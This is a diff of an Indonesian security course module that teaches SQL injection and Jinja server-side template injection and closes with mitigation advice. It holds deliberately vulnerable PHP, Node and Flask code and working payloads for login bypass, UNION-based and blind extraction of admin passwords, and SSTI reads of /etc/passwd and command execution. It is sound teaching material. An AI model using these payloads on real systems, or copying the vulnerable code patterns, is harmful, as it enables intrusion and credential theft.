@@ -1,6 +1,13 @@
-# SQL Injection
+# SQL Injection & Server Side Template Injection
 
-## Topik Pembelajaran
+## Mohon Dibaca Sebelum Lanjut
+
+**&#9888;** **Peringatan:** Segala bentuk serangan _SQL Injection atau SSTI_ tanpa izin pada pemilik layanan/sistem dapat dikenakan **sanksi pidana yang serius**. Segala informasi yang dipaparkan di sini **hanya untuk tujuan pembelajaran** dan **tidak boleh** digunakan untuk aktivitas ilegal.
+
+## SQL Injection
+
+### Topik Pembelajaran
+
 - [Basic SQL Injection](#introduction-to-sql-injection-and-basic-sql-injection)
 - [SQL Injection using Union Method](#sql-injection-using-union-method)
 - [Blind SQL Injection](#blind-sql-injection)
@@ -8,16 +15,14 @@
 - [Condition Based Blind SQL Injection](#condition-based-blind-sql-injection)
 - [SQL Injection Mitigation](#sql-injection-mitigation)
 
-## Mohon Dibaca Sebelum Lanjut
-**&#9888;** **Peringatan:** Segala bentuk serangan _SQL Injection_ tanpa izin pada pemilik layanan/sistem dapat dikenakan **sanksi pidana yang serius**. Segala informasi yang dipaparkan di sini **hanya untuk tujuan pembelajaran** dan **tidak boleh** digunakan untuk aktivitas ilegal.
+### Introduction to SQL Injection and Basic SQL Injection
 
-
-## Introduction to SQL Injection and Basic SQL Injection 
 ![sqli](https://hackaday.com/wp-content/uploads/2014/04/18mpenleoksq8jpg.jpg)
 
-SQL Injection merupakan serangan **_server side_** yang menggunakan database sebagai utilisasi dari serangannya. Serangan ini biasa terjadi karena kurang baiknya implementasi sanitasi user input. Penyerang menyisipkan bahasa SQL untuk melancarkan serangannya yang dapat berdampak pada: file inclusion, RCE, auth bypass, information disclosure, dan lain-lain. Menurut data di [OWASP top 10 tahun 2021](https://owasp.org/www-project-top-ten/). SQL Injection (yang sekarang dikategorikan sebagai injection) masuk kedalam urutan ke-3 serangan yang banyak terjadi. 
+SQL Injection merupakan serangan **_server side_** yang menggunakan database sebagai utilisasi dari serangannya. Serangan ini biasa terjadi karena kurang baiknya implementasi sanitasi user input. Penyerang menyisipkan bahasa SQL untuk melancarkan serangannya yang dapat berdampak pada: file inclusion, RCE, auth bypass, information disclosure, dan lain-lain. Menurut data di [OWASP top 10 tahun 2021](https://owasp.org/www-project-top-ten/). SQL Injection (yang sekarang dikategorikan sebagai injection) masuk kedalam urutan ke-3 serangan yang banyak terjadi.
 
-### Basic SQL Injection
+#### Basic SQL Injection
+
 Salah satu implementasi SQL Injection yang umum untuk dipelajari pertama kali adalah pada auth bypass. Berikut adalah contoh kode, analisislah sebelum lanjut kebawah:
 
 ```php
@@ -26,7 +31,7 @@ Salah satu implementasi SQL Injection yang umum untuk dipelajari pertama kali ad
 require_once('config.php');
 
 if ($_SERVER['REQUEST_METHOD'] == 'POST') {
-    
+
     $username = $_POST['username'];
     $password = $_POST['password'];
 
@@ -42,9 +47,9 @@ if ($_SERVER['REQUEST_METHOD'] == 'POST') {
         if(mysqli_num_rows($result) > 0) {
 
             $user = mysqli_fetch_assoc($result);
-            echo "Welcome, " . $user['name']; 
+            echo "Welcome, " . $user['name'];
         } else {
-            
+
             echo "Invalid username or password";
         }
     }
@@ -52,38 +57,42 @@ if ($_SERVER['REQUEST_METHOD'] == 'POST') {
 ?>
 ```
 
-Apabila kalian belum pernah belajar security sebelumnya, mungkin mengira betnuk kode seperti itu bukanlah masalah yang besar. Namun, apa yang terjadi apabila user memberikan input seperti berikut pada username: ``' or 1=1--``, dan seperti berikut pada password: ``''``, maka script sql yang akan tereksekusi adalah sebagai berikut:
+Apabila kalian belum pernah belajar security sebelumnya, mungkin mengira betnuk kode seperti itu bukanlah masalah yang besar. Namun, apa yang terjadi apabila user memberikan input seperti berikut pada username: `' or 1=1--`, dan seperti berikut pada password: `''`, maka script sql yang akan tereksekusi adalah sebagai berikut:
+
 ```sql
 SELECT * FROM users WHERE username='' or 1=1-- ' AND password=''''
 ```
-terlihat kalau tulisan ``' AND password=''''`` tercomment (tulisannya jadi hijau kalau di format md), dan yang terproses hanyalah sampai ``1=1``. bila kode sql tersebut tereksekusi, maka hasilnya adalah:
+
+terlihat kalau tulisan `' AND password=''''` tercomment (tulisannya jadi hijau kalau di format md), dan yang terproses hanyalah sampai `1=1`. bila kode sql tersebut tereksekusi, maka hasilnya adalah:
 
 1. Database akan mencari username pada table yang namanya `''`, atau yang hasilnya adalah pengecekan boolean 1=1 (yang berarti benar, karena 1 sama dengan 1).
 2. Karena hasilnya true, maka database akan mengembalikan row pertama (karena hasilnya tadi 1=1 adalah true, maka database akan mengambilkan row pertama dalam database). Dan karena row pertama biasanya adalah admin, maka database akan mengira bahwa user login sebagai admin, meskipun username dan passwordnya tidak dimasukkan dengan benar.
 
-## SQL Injection using Union Method
+### SQL Injection using Union Method
 
-### Visible Error Based SQL Injection
+#### Visible Error Based SQL Injection
+
 Visible Error Based SQL Injection adalah serangan SQL Injection yang apabila diberikan sebuah input yang melanggar struktur query, maka errornya akan tampil keluar. Sebagai contoh, lihat kode berikut:
+
 ```js
 app.get("/searchcookies", isAuthenticated, async (req, res, next) => {
   cookies = req.query.cookies;
 
   const query = `SELECT * FROM cookies WHERE flavor = "${cookies}"`;
 
-    pool.query(query, (err, result) => {
-      if(err){
-        return next(err)
-      }
+  pool.query(query, (err, result) => {
+    if (err) {
+      return next(err);
+    }
 
-    return res.status(200).render("index", {cookies: result || []})
-    });
-})
+    return res.status(200).render("index", { cookies: result || [] });
+  });
+});
 ```
 
 Hasil dari query cookie dikembalikan ke frontend sehingga dapat diproses untuk ditampilkan di website. Bila kita analisis, kita bisa mengetahui bahwa kita bisa saja mengescape dari pencarian flavor dan menambahkan karakter yang melanggar struktur query. Inilah yang dimaksud dengan visible SQL Injection.
 
-Sebagai contoh, kita bisa menambahkan karakter ``"``, sehingga struktur query menjadi seperti berikut:
+Sebagai contoh, kita bisa menambahkan karakter `"`, sehingga struktur query menjadi seperti berikut:
 
 ```sql
 SELECT * FROM cookies WHERE flavor = """
@@ -93,32 +102,34 @@ Hasil dari query tersebut akan menampilkan error. Berarti tidak dilakukan sanita
 
 Contoh serangan yang bisa kita lakukan adalah menggunakan **union** untuk mendapatkan result lebih dari hasil querynya. Bagaimana caranya?
 
-### Union Method Attack
+#### Union Method Attack
 
-[UNION](https://www.w3schools.com/sql/sql_union.asp) di SQL merupakan salah satu perintah yang berguna untuk menggabungkan dua atau lebih hasil ``SELECT`` dari query. Sebagai contoh, kalian ingin melakukan query dari 2 tabel ``users`` dan ``informations``, kalian bisa melakukannya seperti berikut:
+[UNION](https://www.w3schools.com/sql/sql_union.asp) di SQL merupakan salah satu perintah yang berguna untuk menggabungkan dua atau lebih hasil `SELECT` dari query. Sebagai contoh, kalian ingin melakukan query dari 2 tabel `users` dan `informations`, kalian bisa melakukannya seperti berikut:
+
 ```sql
-SELECT u_name, u_age, u_phone FROM users 
-UNION 
+SELECT u_name, u_age, u_phone FROM users
+UNION
 SELECT i_title, i_desc, i_time FROM informations
 ```
+
 hasilnya nanti akan terdapat result query dari query dari SELECT pertama dari table users, dan SELECT kedua dari table informations. Perlu diperhatikan bahwa penggunaan union harus menghasilkan jumlah column yang sama, apabila tidak, maka hasilnya akan error.
 
 Nah, union ini bisa kita manfaatkan untuk melakukan eksploitasi SQL Injection dengan harapan kita bisa mendapatkan hasil yang lebih variatif dari query pertama. Sebagai contoh, suatu database memiliki struktur table seperti berikut:
 **Users Table:**
 
-| Field    | Type          | Constraints         |
-|----------|---------------|---------------------|
-| id       | INTEGER       | PRIMARY KEY, AUTO_INCREMENT |
-| username | varchar(255)  | NOT NULL, UNIQUE    |
-| password | varchar(255)  | NOT NULL            |
+| Field    | Type         | Constraints                 |
+| -------- | ------------ | --------------------------- |
+| id       | INTEGER      | PRIMARY KEY, AUTO_INCREMENT |
+| username | varchar(255) | NOT NULL, UNIQUE            |
+| password | varchar(255) | NOT NULL                    |
 
 **Cookies Table:**
 
-| Field   | Type          | Constraints         |
-|---------|---------------|---------------------|
-| id      | INTEGER       | PRIMARY KEY, AUTO_INCREMENT |
-| flavor  | varchar(255)  | NOT NULL            |
-| name    | varchar(255)  | NOT NULL            |
+| Field  | Type         | Constraints                 |
+| ------ | ------------ | --------------------------- |
+| id     | INTEGER      | PRIMARY KEY, AUTO_INCREMENT |
+| flavor | varchar(255) | NOT NULL                    |
+| name   | varchar(255) | NOT NULL                    |
 
 Berdasarkan kode program yang rentan sebelumnya, kita bisa melakukan pencarian pada table users dengan cara membuat payload seperti ini:
 
@@ -126,7 +137,7 @@ Berdasarkan kode program yang rentan sebelumnya, kita bisa melakukan pencarian p
 chocolate chip" union select username, password, null from users-- -
 ```
 
-kenapa kita perlu menambahkan ``-- -`` pada akhir query, karena kita perlu melakukan commenting sehingga petik 2 di akhir query orisinil dan segala query di belakangnya tidak diikutkan dalam eksekusi perintah SQL. Kira-kira berikut merupakan hasil akhir query dari payload SQL Injection yang kita buat:
+kenapa kita perlu menambahkan `-- -` pada akhir query, karena kita perlu melakukan commenting sehingga petik 2 di akhir query orisinil dan segala query di belakangnya tidak diikutkan dalam eksekusi perintah SQL. Kira-kira berikut merupakan hasil akhir query dari payload SQL Injection yang kita buat:
 
 ```sql
 SELECT * FROM cookies WHERE flavor = "chocolate chip" union select username, password, null from users-- -"
@@ -134,14 +145,16 @@ SELECT * FROM cookies WHERE flavor = "chocolate chip" union select username, pas
 
 Dengan payload tersebut, kita bisa mendapatkan konten dari tables users.
 
-## Blind SQL Injection
+### Blind SQL Injection
 
-Oke, sebelumnya kita belajar serangan SQL Injection yang hasilnya terlihat. Lah, memangnya ada serangan SQL Injection yang hasilnya tidak terlihat? Ada dong. Sebenarnya bukan tidak terlihat, tetapi hasil serangannya tidak secara eksplisit ditampilkan ke user. Serangan ini disebut ``Blind SQL Injection``. Apabila kalian sadar, authentication bypass yang kita lakukan di awal modul adalah salah satu contoh dari teknik ini. Dimana kita tidak mendapatkan hasil dari querynya secara eksplisit. Ada 2 teknik yang akan kita gunakan dalam blind SQL Injection, yakni Time Based SQL Injection, dan Condition Based SQL Injection.
+Oke, sebelumnya kita belajar serangan SQL Injection yang hasilnya terlihat. Lah, memangnya ada serangan SQL Injection yang hasilnya tidak terlihat? Ada dong. Sebenarnya bukan tidak terlihat, tetapi hasil serangannya tidak secara eksplisit ditampilkan ke user. Serangan ini disebut `Blind SQL Injection`. Apabila kalian sadar, authentication bypass yang kita lakukan di awal modul adalah salah satu contoh dari teknik ini. Dimana kita tidak mendapatkan hasil dari querynya secara eksplisit. Ada 2 teknik yang akan kita gunakan dalam blind SQL Injection, yakni Time Based SQL Injection, dan Condition Based SQL Injection.
 
-### Time Based SQL Injection
-Time Based SQL Injection merupakan serangan yang memanfaatkan command [SLEEP()](https://sqlhints.com/2016/10/11/sleep-command-in-sql-server/). Command sleep akan menyebabkan query tertunda dalam rentang waktu tertentu. Teknik ini bisa digunakan untuk memvalidasi apakah hasil query blind kita memberikan result atau tidak. 
+#### Time Based SQL Injection
+
+Time Based SQL Injection merupakan serangan yang memanfaatkan command [SLEEP()](https://sqlhints.com/2016/10/11/sleep-command-in-sql-server/). Command sleep akan menyebabkan query tertunda dalam rentang waktu tertentu. Teknik ini bisa digunakan untuk memvalidasi apakah hasil query blind kita memberikan result atau tidak.
 
 Berikut adalah contoh kode flask yang mengembalikan produk berdasarkan ID:
+
 ```python
 from flask import Flask, request
 import sqlite3
@@ -154,15 +167,15 @@ def get_product():
 
     conn = sqlite3.connect('products.db')
     cursor = conn.cursor()
-    
+
     # Vulnerable query
     query = "SELECT * FROM products WHERE id=" + product_id
-    
+
     cursor.execute(query)
     result = cursor.fetchone()
-    
+
     conn.close()
-    
+
     if result:
         return f"Product found"
     else:
@@ -173,16 +186,20 @@ if __name__ == '__main__':
 ```
 
 Kita bisa melakukan crafting payload sepertit berikut untuk mengeksfiltrasi data pada table lain:
+
 ```SQL
-chocolate chip" AND IF(SUBSTRING((SELECT password from users WHERE user='admin'),1,1)='a',SLEEP(5),0)-- - 
+chocolate chip" AND IF(SUBSTRING((SELECT password from users WHERE user='admin'),1,1)='a',SLEEP(5),0)-- -
 ```
+
 Kita breakdown satu-satu:
+
 1. (cond) AND (cond); Command ini berfungsi untuk melakukan operasi boolean yang akan return true apa bila kondisi sebelah kanan dan kirinya adalah tidak false
 2. IF(Cond, if true, if false); Command ini berfungsi untuk pengecekan condition, dimana parameter pertama berfungsi untuk condition yang kita cek, paramter kedua adalah return ketika kondisi true, dan parameter ketiga adalah return ketika kondisi false
 3. SUBSTRING(STRINGS, index, length); command ini berfungsi untuk mengambil substring dari dengan index dan panjang tertentu.
 4. SLEEP(TIME); Fungsi untuk melakukan sleep query.
 
 Kira-kira berikut hasil query akhirnya:
+
 ```SQL
 SELECT * FROM cookies WHERE flavour="chocolate chips" AND IF(SUBSTRING((SELECT password from users WHERE user='admin'),1,1)='a',SLEEP(5),0)-- -
 ```
@@ -191,12 +208,12 @@ Apabila hasil dari eksfiltrasi data itu valid, maka query akan disleep selama be
 
 Perlu diperhatikan bahwa perintah sql bisa berbeda-beda setiap jenis databasenya, untuk sehingga kalian perlu menyesuaikan perintahnya dengan database yang dimiliki oleh sistem.
 
-
-### Condition Based Blind SQL Injection
+#### Condition Based Blind SQL Injection
 
 Condition Based Blind SQL Injection ini bisa dilakukan dengan kalian mengetahui apakah hasil dari query tersebut valid atau tidak. Bisa dengan cara apabila hasil query valid, maka ada kondisi yang ter-reflect di website, sebaliknya, maka hasilnya tidak akan tampil.
 
 Lihatlah kode Backend berikut:
+
 ```javascript
 //Kode Backend
 app.get("/searchcookies", isAuthenticated, async (req, res, next) => {
@@ -204,21 +221,22 @@ app.get("/searchcookies", isAuthenticated, async (req, res, next) => {
 
   const query = `SELECT DISTINCT * FROM cookies WHERE flavor = "${cookies}"`;
 
-    pool.query(query, (err, result) => {
-      if(err){
-        return next(err)
-      }
-    
-    if(result){
-      result = "The Cookie exists"
+  pool.query(query, (err, result) => {
+    if (err) {
+      return next(err);
     }
 
-    return res.status(200).render("index", {cookies: result || ""})
-    });
-})
+    if (result) {
+      result = "The Cookie exists";
+    }
+
+    return res.status(200).render("index", { cookies: result || "" });
+  });
+});
 ```
 
 Frontend:
+
 ```javascript
 //Kode Frontend
 <!DOCTYPE html>
@@ -258,16 +276,18 @@ Frontend:
 ```
 
 Hasil dari query hanya menunjukkan apakah hasil querynya exist atau tidak tanpa menampilkan hasilnya. Kita dapat mengeksploitasi untuk mendapatkan data lain dengan cara:
+
 ```sql
 chocolate chip" AND (SELECT SUBSTRING(password,1,1) from users where username = 'admin') = 'c' -- -
 ```
 
 Sehingga hasil query adalah sebagai berikut:
+
 ```sql
 SELECT DISTINCT * FROM cookies WHERE flavor = "chocolate chip" AND (SELECT SUBSTRING(password,1,1) from users where username = 'admin') = 'c' -- -"
 ```
 
-Hasilnya adalah, apabila substring pertama dari password admin sesuai, maka akan muncul string ``The Cookie exist`` di frontend.
+Hasilnya adalah, apabila substring pertama dari password admin sesuai, maka akan muncul string `The Cookie exist` di frontend.
 
 ### Tips Melakukan Eksfiltrasi Data dengan Blind SQL Injection
 
@@ -278,54 +298,228 @@ Ada beberapa tahapan yang disarankan untuk kalian lakukan pada implementasi blin
 3. Ketahui panjang dari data yang mau kalian ambil. (atau cukup iterasi sampai kembali ke karakter yang pertama kali digunakan untuk menebak)
 4. Ekstrak datanya.
 
+#### Cheatsheet SQL Injection
 
-### Cheatsheet SQL Injection
 [Cheat Sheet by portswigger](https://portswigger.net/web-security/sql-injection/cheat-sheet)
 
 ### Automation Tools to Check SQL Injection
+
 [SQLMAP](https://github.com/sqlmapproject/sqlmap)
 
-## SQL Injection Mitigation
+### SQL Injection Mitigation
 
 SQL Injection merupakan salah satu kelemahan yang memiliki dampak besar tetapi cukup mudah untuk diatasi. Beberapa solusi yang bisa dilakukan adalah:
 
-### Lakukan Sanitasi Pada User Input
+#### Lakukan Sanitasi Pada User Input
+
 Ini merupakan cara manual yang bisa kalian lakukan, sesederhan alakukan sanitasi pada user input, seperti menambahkan escape string dan blacklisting input dari user sehingga string yang masuk ke query akan ditangani selayaknya sebuah string, sehingga tidak tereksekusi.
 
 Contoh fungsi sanitasi yang bisa dipakai pada beberapa bahasa pemrograman:
 
-#### PHP
+##### PHP
 
-1. ``mysqli_real_escape_string()`` - Escapes special characters in a string for use in an SQL statement.
-2. ``PDO::quote()`` - Quotes a string for use in a query.
-3. ``htmlspecialchars()`` - Converts special characters to HTML entities.
-4. ``filter_var()`` - Filters a variable with a specified filter (e.g., FILTER_SANITIZE_STRING).
-5. ``addslashes()`` - Adds backslashes before certain characters in a string.
-6. ``strip_tags()`` - Strips HTML and PHP tags from a string.
+1. `mysqli_real_escape_string()` - Escapes special characters in a string for use in an SQL statement.
+2. `PDO::quote()` - Quotes a string for use in a query.
+3. `htmlspecialchars()` - Converts special characters to HTML entities.
+4. `filter_var()` - Filters a variable with a specified filter (e.g., FILTER_SANITIZE_STRING).
+5. `addslashes()` - Adds backslashes before certain characters in a string.
+6. `strip_tags()` - Strips HTML and PHP tags from a string.
 
-#### JavaScript
-1. ``encodeURIComponent()`` - Encodes a URI component.
-2. ``escape()`` - Encodes a string (deprecated, but still in use).
-3. ``DOMPurify.sanitize()`` (with the DOMPurify library) - Sanitizes HTML and prevents XSS.
-sanitize-html (npm package) - Library to sanitize HTML.
-4. ``validator.escape()`` (with the validator npm package) - Escapes input to make it safe for inclusion in HTML.
+##### JavaScript
 
-#### Python
-1. ``str.encode('utf-8', 'ignore')`` - Encodes a string using the specified encoding.
-2. ``html.escape()`` - Escapes special characters to HTML-safe sequences.
-3. ``cgi.escape()`` - Escapes special characters to HTML-safe sequences (Python 2, deprecated in Python 3).
-4. ``urllib.parse.quote()`` - Percent-encodes a string for URL components.
-5. ``bleach.clean()`` - Sanitizes an HTML fragment and prevents XSS (using the Bleach library).
-6. ``markupsafe.escape()`` - Escapes strings for safe HTML and XML.
+1. `encodeURIComponent()` - Encodes a URI component.
+2. `escape()` - Encodes a string (deprecated, but still in use).
+3. `DOMPurify.sanitize()` (with the DOMPurify library) - Sanitizes HTML and prevents XSS.
+   sanitize-html (npm package) - Library to sanitize HTML.
+4. `validator.escape()` (with the validator npm package) - Escapes input to make it safe for inclusion in HTML.
 
-#### Golang
-1. ``html.EscapeString()`` - Escapes special characters to HTML-safe sequences.
-2. ``url.QueryEscape()`` - Escapes a string so it can be safely placed inside a URL query.
-3. ``sql.DB.Exec() / sql.DB.Query()`` with parameterized queries - Prevents SQL injection.
-4. ``template.HTMLEscapeString()`` - Escapes a string for HTML.
-5. ``template.JSEscapeString()`` - Escapes a string for 
-JavaScript.
+##### Python
+
+1. `str.encode('utf-8', 'ignore')` - Encodes a string using the specified encoding.
+2. `html.escape()` - Escapes special characters to HTML-safe sequences.
+3. `cgi.escape()` - Escapes special characters to HTML-safe sequences (Python 2, deprecated in Python 3).
+4. `urllib.parse.quote()` - Percent-encodes a string for URL components.
+5. `bleach.clean()` - Sanitizes an HTML fragment and prevents XSS (using the Bleach library).
+6. `markupsafe.escape()` - Escapes strings for safe HTML and XML.
+
+##### Golang
+
+1. `html.EscapeString()` - Escapes special characters to HTML-safe sequences.
+2. `url.QueryEscape()` - Escapes a string so it can be safely placed inside a URL query.
+3. `sql.DB.Exec() / sql.DB.Query()` with parameterized queries - Prevents SQL injection.
+4. `template.HTMLEscapeString()` - Escapes a string for HTML.
+5. `template.JSEscapeString()` - Escapes a string for
+   JavaScript.
+
+#### Gunakan Framework
+
+Framework menjadi cara otomatis kalian dalam melakukan sanitasi user input. ORM pada framework kebanyakan telah melakukan sanitasi pada user input (selama digunakan sesuai fungsi seharusnya). Sehingga kalian tidak perlu repot-repot melakukan blacklisting atau sanitasi.
+
+## Server Side Template Injection
+
+### Topik Pembelajaran
+
+- [Apa itu SSTI?](#apa-itu-ssti)
+- [Jinja - Python](#jinja---python)
+- [Serangan SSTI](#serangan-ssti)
+- [Resource](#resource)
+
+### Apa itu SSTI?
+
+![](https://miro.medium.com/1*QN2j2ANK_khfQ-uPqQReVQ.jpeg)
+
+Jika kita berbicara tentang SSTI, maka akan erat kaitannya dengan **Template Engine**, lalu apa itu? Template Engine adalah alat (mungkin akan lebih mudah kalian anggap _seperti compiler_), dimana tujuannya adalah untuk bisa memproses sebuah data ke-dalam template (biasanya HTML), dimana prosesnya terjadi pada **server side**.
+
+Server Side Template Injection atau lebih biasa dikenal dengan **SSTI** adalah serangan yang terjadi pada sebuah _template engine_ dari aplikasi. Serangan ini bisa terjadi ketika penggunaan _template engine_ tersebut memiliki kesalahan implementasi, sehingga penyerang dapat memasukkan _expression_ atau sebuah kode berbahaya ke dalam template tersebut yang kemudian akan dieksekusi oleh sebuah engine untuk dirender kembali.
+
+Saat ini ada banyak sekali **template engine** yang tersedia dan bisa digunakan, bergantung dengan bahasa pemrograman yang dipakai, dapat dilihat disini untuk lebih lengkapnya https://github.com/sshailabh/awesome-template-engine. Dari banyaknya template engine yang tersedia tentu tidak bisa semua dicover dalam modul ini, karena masing - masing template engine memiliki cara kerja dan sintaks nya masing - masing.
+
+### Jinja - Python
+
+Pada modul kali ini akan difokuskan untuk memperdalam dan mempelajari template engine yaitu **Jinja** yang berasal dari bahasa pemrograman **Python**, dan biasanya sering digunakan dengan framework seperti **Flask**
+
+- [Dokumentasi Python](https://docs.python.org/3/)
+- [Dokumentasi Jinja](https://jinja.palletsprojects.com/)
+- [Dokumentasi Flask](https://flask.palletsprojects.com/)
+
+> [!NOTE]
+> Pada modul ini tidak akan membahas tata cara penggunaan Python, Jinja, dan Flask secara spesifik, jadi silahkan pelajari lebih lanjut secara mandiri cara kerja masing - masing.
+
+#### Simple Server
+
+Kita akan coba buat simple server yang memanfaatkan template engine khususnya adalah Jinja. Bisa buat server seperti berikut ini:
+
+```python
+from flask import Flask, render_template_string
+
+app = Flask(__name__)
 
 
-### Gunakan Framework
-Framework menjadi cara otomatis kalian dalam melakukan sanitasi user input. ORM pada framework kebanyakan telah melakukan sanitasi pada user input (selama digunakan sesuai fungsi seharusnya). Sehingga kalian tidak perlu repot-repot melakukan blacklisting atau sanitasi. 
+@app.route("/")
+def home():
+    course = "Ethical Hacking"
+    return render_template_string(
+        "<h1>Welcome to the {{ course }} Course</h1>", course=course
+    )
+
+
+if __name__ == "__main__":
+    app.run(debug=True)
+```
+
+<img width="1913" height="373" alt="image" src="https://github.com/user-attachments/assets/ababdf2f-cbda-4b86-af96-72b53268fe92" />
+
+Ini adalah aplikasi simple yang hanya merender variabel **course** ke dalam sebuah template, yang mana dengan Jinja sintaks hal tersebut dapat dilakukan dan diproses oleh template engine Jinja untuk kemudian bisa dirender.
+
+#### Implementasi yang Salah
+
+Aplikasi simple server diatas merupakan implementasi yang benar, dimana cara pemrosesan langsung dilakukan dengan melakukan _pass arguments_ dan kemudian ditangkap dengan sintaks Jinja secara langsung, namun jika implementasinya seperti berikut ini:
+
+```python
+from flask import Flask, render_template_string
+
+app = Flask(__name__)
+
+
+@app.route("/")
+def home():
+    course = "Ethical Hacking"
+    return render_template_string(f"<h1>Welcome to the {course} Course</h1>")
+
+
+if __name__ == "__main__":
+    app.run(debug=True)
+```
+
+Pembuatan aplikasi diatas adalah cara yang salah, karena jika dilihat bahwa aplikasi tersebut tidak menggunakan sintaks Jinja secara langsung untuk memproses data nya, melainkan langsung memasukkan datanya ke dalam _string python_.
+
+<img width="1620" height="350" alt="image" src="https://github.com/user-attachments/assets/927374e0-1df6-4453-894e-a27c0980357a" />
+
+Jika dilihat memang terlihat sama saja, dan sepertinya tidak ada yang salah, namun apabila variabel **course** ini dapat dikontrol oleh penyerang dan penyerang memasukkan kode - kode berbahaya maka ini akan terjadi SSTI.
+
+### Serangan SSTI
+
+#### Pengenalan Serangan
+
+Dari section sebelumnya coba kita dapat ubah aplikasi nya menjadi seperti ini:
+
+```python
+from flask import Flask, render_template_string, request
+
+app = Flask(__name__)
+
+
+@app.route("/")
+def home():
+    course = request.args.get("course", "Ethical Hacking")
+    return render_template_string(f"<h1>Welcome to the {course} Course</h1>")
+
+
+if __name__ == "__main__":
+    app.run(debug=True)
+```
+
+Sekarang, isi dari variabel **course** dapat dikontrol dari request parameter query yang dilakukan oleh pengguna (bisa jadi penyerang).
+
+<img width="1916" height="372" alt="image" src="https://github.com/user-attachments/assets/aa7e31cc-5125-4069-babf-74361d0fe871" />
+
+Lantas, apa yang akan terjadi jika semisal kita memasukkan sintaks Jinja pada parameter query tersebut?. Cara paling mudah yang biasa dilakukan oleh Pentester adalah dengan menginputkan basic input, seperti:
+
+```jinja
+{{ 7 * 7 }}
+```
+
+Jika aplikasi menghasilkan respon **49** maka artinya aplikasi tersebut rentan dengan SSTI, karena seperti yang kita tahu bahwa setiap data pada Template Engine akan diproses sebagaimana mestinya (silahkan baca dokumentasi kembali).
+
+<img width="1914" height="399" alt="image" src="https://github.com/user-attachments/assets/a920c8ec-4cb3-438b-acbb-f9ccb0ba7f7d" />
+
+Dan dari hasil percobaan pada gambar diatas ternyata benar, bahwa data akan diproses, ini terjadi karena kita memasukkan sintaks Jinja ke dalam sebuah string yang diproses menggunakan fungsi **render_template_string**.
+
+#### Serangan Lanjutan
+
+Setelah mengetahui bahwa target memiliki kerentanan SSTI, maka selanjutnya adalah melakukan serangan lanjutan, lalu apa saja yang biasanya dapat dicapai dari serangan lanjutan ini?
+
+- Membaca config
+- Mengeksekusi kode python
+- Membaca sebuah file
+- Mendapatkan shell (RCE) / kendali penuh ke-server
+- dll
+
+Ada beberapa sintaks yang dapat digunakan untuk mengeksekusi lebih lanjut serangan tersebut, berikut adalah contoh - contoh nya:
+
+1. Membaca config aplikasi
+
+```jinja
+{{ config }}
+```
+
+2. Eksekusi kode python
+
+```jinja
+{{ self.__init__.__globals__.__builtins__['exec']('print("Hello World")') }}
+```
+
+3. Membaca sebuah file
+
+```jinja
+{{ self.__init__.__globals__.__builtins__['open']('/etc/passwd').read() }}
+```
+
+4. Akses shell (RCE)
+
+```jinja
+{{ self.__init__.__globals__.__builtins__['__import__']('os').popen('id').read() }}
+```
+
+<img width="1487" height="267" alt="image" src="https://github.com/user-attachments/assets/b8eb0065-6c9e-45c0-9140-dee4046b1186" />
+
+Diatas adalah contoh beberapa teknik yang dapat digunakan, dan tentunya masih ada banyak sekali teknik - teknik yang dapat dilakukan selain menggunakan cara - cara diatas, jika sudah paham bagaimana cara Python bekerja akan lebih mempermudah bagaimana mencari kombinasi - kombinasi serangan yang dapat dilakukan.
+
+### Resource
+
+Berikut adalah resource - resource yang dapat dijadikan acuan dan sumber belajar lainnya:
+
+- https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/Python.md#jinja2
+- https://pequalsnp-team.github.io/cheatsheet/flask-jinja2-ssti
+- https://onsecurity.io/article/server-side-template-injection-with-jinja2/
+- https://tryhackme.com/room/learnssti
